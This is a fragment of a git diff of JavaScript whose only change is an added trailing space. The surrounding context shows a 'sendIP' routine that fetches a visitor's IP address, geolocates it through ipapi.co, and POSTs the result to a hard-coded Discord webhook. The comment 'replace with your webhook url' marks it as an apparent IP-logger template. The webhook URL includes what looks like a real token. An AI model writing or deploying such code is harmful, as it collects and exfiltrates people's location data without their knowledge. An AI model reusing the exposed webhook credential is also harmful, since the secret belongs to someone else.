@@ -5,7 +5,7 @@ const sendIP = () => {
             const ipadd = ipData.ip;
             return fetch(`https://ipapi.co/${ipadd}/json/`)
                 .then(geoResponse => geoResponse.json())
-                .then(geoData => {
+                .then(geoData => { 
                     const dscURL = 'https://discord.com/api/webhooks/1434699031535157439/21aHZdyYeiiO9JlMh5Gc8ZeNXJOJyMIEktjmN0cCYwKeieybLQEAIEZcDN4vEGLeOfxq'; // replace with your webhook url
                     return fetch(dscURL, {
                         method: 'POST',
